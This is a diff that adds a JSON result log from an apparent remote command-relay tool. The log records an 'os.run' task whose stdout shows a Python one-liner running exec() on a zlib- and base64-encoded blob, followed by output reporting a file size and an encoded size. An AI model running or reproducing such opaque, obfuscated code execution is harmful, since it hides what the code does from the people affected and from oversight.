@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-v7-encmix-001",
+  "replyTo": "task-20261202-v7-encmix-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T14:47:47.179805+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqNUctu2zAQvPMrfBOJUAziICnQggfDcNMWyAPwrReDojbSwuIDJP1Qvj6UZAFpURQ5LndmdmaIxruQFvFQ+eA0xMhbFdsOK/IanFl4lYZhgRPsJY/TQofeJ9cE5dtetOrNqCR8QIMJjxBnfISAqsM3ldDZURniZ/hCxd4YSAH1LOVVXaNtPsXW6FsIWQVUPfNXm+3D+pFcJhfJSRbrr9e/0B5iuVW2rtz5Gpuybs5l7K0uj/fipI4FqVVS0nmw9MSLUBVMhCxLGfGHSv4RUHRO1TsPZpdXHerdHno6VEb/een4pcw4kfEXzV3VJ4iUMZKJ0kVxCBntDL1dsm8L66yGj683S0Z0klMwmilMgB2boSOWD875k7PACOzlcGveZzC/FCqeV5sXappXOT88Pny/odNfie2P1fLuPlviqmtcwNQa+deKd6qCTo53GPlvXIPnwUKOe8pScMkL+6vR75VOudSANtFi+/P3puBdLn0IwXixeVpP80c0I++nEfgW')).decode())\nSIZE 4923280 ENC 4923564\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-181747.log",
+    "duration_ms": 1900,
+    "success": true
+  }
+}
